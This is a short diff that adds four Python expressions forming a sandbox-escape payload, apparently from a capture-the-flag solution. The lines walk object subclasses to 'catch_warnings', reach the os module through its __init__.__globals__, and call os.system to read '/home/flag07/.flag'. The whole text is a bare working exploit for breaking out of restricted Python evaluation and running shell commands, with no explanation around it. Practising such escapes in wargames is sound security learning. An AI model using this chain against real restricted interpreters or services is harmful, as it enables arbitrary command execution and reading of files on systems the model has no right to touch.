@@ -1,0 +1,4 @@
+().__class__.__base__.__subclasses__()
+list(map(lambda x: x.__name__, ().__class__.__base__.__subclasses__())).index('catch_warnings')
+().__class__.__base__.__subclasses__()[165].__init__.__globals__.keys()
+().__class__.__base__.__subclasses__()[165].__init__.__globals__['sys'].modules['os'].system('cat /home/flag07/.flag')
